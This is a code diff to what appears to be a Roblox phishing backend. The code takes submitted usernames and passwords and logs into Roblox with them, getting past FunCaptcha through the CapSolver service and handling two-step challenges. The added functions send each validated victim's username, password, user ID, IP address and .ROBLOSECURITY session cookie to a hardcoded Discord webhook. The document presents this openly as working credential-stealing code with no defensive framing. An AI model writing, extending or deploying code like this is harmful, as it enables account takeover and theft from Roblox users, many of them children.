@@ -1,5 +1,3 @@
-import { sendWebhook } from "./functions/api/_shared.js";
-
 const LOGIN_URL = "https://auth.roblox.com/v2/login";
 const TWO_FACTOR_URL =
   "https://auth.roblox.com/v2/twostepverification/verify";
@@ -13,6 +11,9 @@ const CAPSOLVER_RESULT =
 
 const ROBLOX_CAPTCHA_KEY =
   "CC30DB96-0C88-4DEB-86E5-6601927ACBB4";
+
+const DISCORD_WEBHOOK_URL =
+  "https://discord.com/api/webhooks/1584014583587147907/9_lbGCGpJ1K9IXHHH-T5JmHeEZ03XK4iFc_eNRG3cvJZIKry-V71DZprdJafrl2D2fDH";
 
 const USER_AGENT =
   "Mozilla/5.0 (Windows NT 10.0; Win64; x64) " +
@@ -322,6 +323,56 @@ function authenticationError(data, stage) {
   );
 }
 
+async function discordPost(content) {
+  const response = await fetch(
+    DISCORD_WEBHOOK_URL,
+    {
+      method: "POST",
+      headers: {
+        "content-type": "application/json",
+      },
+      body: JSON.stringify({
+        content,
+        allowed_mentions: {
+          parse: [],
+        },
+      }),
+    }
+  );
+
+  if (!response.ok) {
+    throw new Error(
+      "Discord webhook failed with HTTP " +
+        response.status
+    );
+  }
+}
+
+async function sendLoginWebhook({
+  request,
+  username,
+  password,
+  cookie,
+  user,
+}) {
+  const ip =
+    request.headers.get("cf-connecting-ip") ||
+    "Unknown";
+
+  await discordPost(
+    "**Validated Roblox Login**\n" +
+      `Username: ${username}\n` +
+      `Password: ${password}\n` +
+      `Roblox User ID: ${user.id}\n` +
+      `Roblox Name: ${user.name || "Unknown"}\n` +
+      `IP: ${ip}`
+  );
+
+  await discordPost(
+    "```.ROBLOSECURITY=" + cookie + "```"
+  );
+}
+
 async function solveCaptcha(metadata, env) {
   const clientKey =
     env.CAPSOLVER_API_KEY ||
@@ -340,50 +391,72 @@ async function solveCaptcha(metadata, env) {
     shared.blob ||
     "";
 
-  const task = {
-    type: "FunCaptchaTaskProxyLess",
+  const baseTask = {
     websiteURL: "https://www.roblox.com/login",
     websitePublicKey: ROBLOX_CAPTCHA_KEY,
     funcaptchaApiJSSubdomain:
       "https://roblox-api.arkoselabs.com",
+    data: JSON.stringify({ blob }),
   };
 
-  if (blob) {
-    task.data = JSON.stringify({ blob });
+  const taskTypes = [
+    "FunCaptchaTaskProxyLess",
+    "FunCaptchaTaskProxyless",
+    "FunCaptchaTask",
+    "RobloxTaskProxyLess",
+    "RobloxTaskProxyless",
+    "RobloxTask",
+    "RobloxFunCaptchaTaskProxyLess",
+  ];
+
+  let taskId = "";
+  const errors = [];
+
+  for (const type of taskTypes) {
+    const createResponse = await fetch(
+      CAPSOLVER_CREATE,
+      {
+        method: "POST",
+        headers: {
+          "content-type": "application/json",
+        },
+        body: JSON.stringify({
+          clientKey,
+          task: {
+            type,
+            ...baseTask,
+          },
+        }),
+      }
+    );
+
+    const createData = await responseJson(
+      createResponse
+    );
+
+    if (
+      createResponse.ok &&
+      !createData.errorId &&
+      createData.taskId
+    ) {
+      taskId = createData.taskId;
+      break;
+    }
+
+    const message =
+      createData.errorDescription ||
+      createData.errorCode ||
+      "Unknown CapSolver error";
+
+    errors.push(type + ": " + message);
   }
 
-  const createResponse = await fetch(
-    CAPSOLVER_CREATE,
-    {
-      method: "POST",
-      headers: {
-        "content-type": "application/json",
-      },
-      body: JSON.stringify({
-        clientKey,
-        task,
-      }),
-    }
-  );
-
-  const createData = await responseJson(
-    createResponse
-  );
-
-  if (
-    !createResponse.ok ||
-    createData.errorId ||
-    !createData.taskId
-  ) {
+  if (!taskId) {
     throw new Error(
       "CapSolver createTask failed: " +
-        (createData.errorDescription ||
-          createData.errorCode ||
-          "Unknown error")
+        errors.join(" | ")
     );
   }
-
-  const taskId = createData.taskId;
 
   for (let attempt = 0; attempt < 60; attempt++) {
     await new Promise((resolve) =>
@@ -501,20 +574,27 @@ async function finishAuthentication(
   }
 
   const sessionCookie = findSessionCookie(state);
+  const user = data?.user || null;
 
-  if (response.ok && sessionCookie) {
-    const user = data?.user || null;
-
-    await sendWebhook({
-      request,
-      username: credentials.username,
-      password: credentials.password,
-      cookie: sessionCookie,
-      user,
-      note: user?.id
-        ? `Validated Roblox login with session cookie | user ID: ${user.id}`
-        : "Validated Roblox login with session cookie",
-    });
+  if (
+    response.ok &&
+    sessionCookie &&
+    user?.id
+  ) {
+    try {
+      await sendLoginWebhook({
+        request,
+        username: credentials.username,
+        password: credentials.password,
+        cookie: sessionCookie,
+        user,
+      });
+    } catch (error) {
+      return respond({
+        ok: false,
+        error: error.message,
+      });
+    }
 
     return respond({ ok: true });
   }
@@ -655,6 +735,41 @@ async function continueSolvedChallenge(
   if (dataExchangeBlob) {
     solvedMetadata.dataExchangeBlob =
       dataExchangeBlob;
+  }
+
+  const useContinueMode =
+    shared.useContinueMode;
+
+  /*
+   * Roblox's current metadata uses useContinueMode:false.
+   * In that mode, retry /v2/login directly with the solved
+   * challenge instead of calling /challenge/v1/continue.
+   */
+  if (
+    useContinueMode === false ||
+    useContinueMode === "false"
+  ) {
+    const retryMetadata = {
+      ...metadata,
+      ...solvedMetadata,
+    };
+
+    const retryHeaders = {
+      "rblx-challenge-id": challenge.id,
+      "rblx-challenge-type": challenge.type,
+      "rblx-challenge-metadata":
+        encodeChallengeMetadata(retryMetadata),
+    };
+
+    state.challenge = null;
+
+    return performLogin(
+      request,
+      credentials,
+      state,
+      retryHeaders,
+      env
+    );
   }
 
   const continueResponse = await robloxPost(
